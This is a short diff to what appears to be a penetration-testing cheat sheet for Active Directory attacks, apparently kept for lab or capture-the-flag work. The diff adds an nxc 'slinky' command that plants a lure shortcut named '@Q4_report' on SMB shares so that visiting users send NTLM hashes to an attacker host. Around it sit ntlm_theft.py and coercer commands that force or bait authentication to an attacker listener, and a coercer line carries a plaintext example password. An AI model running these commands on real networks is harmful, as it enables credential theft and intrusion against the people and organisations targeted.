@@ -2224,6 +2224,13 @@ ntlm_theft.py --generate all --server $IP --filename anyname
 coercer coerce -t 10.1.219.178 -l 10.200.148.210 -u h.potch -p 'NewPass123!' -d BUILDINGMAGIC.LOCAL
 coercer coerce -t $IP -l $KALI -u $USER -p $PASS -d $DOMAIN
 
+方法三 
+
+nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$ATTACKER NAME=@Q4_report
+
+
+
+
 time! 
 sudo ntpdate "$IP"                     # date -u         sudo ntpdate -q "$IP"
 
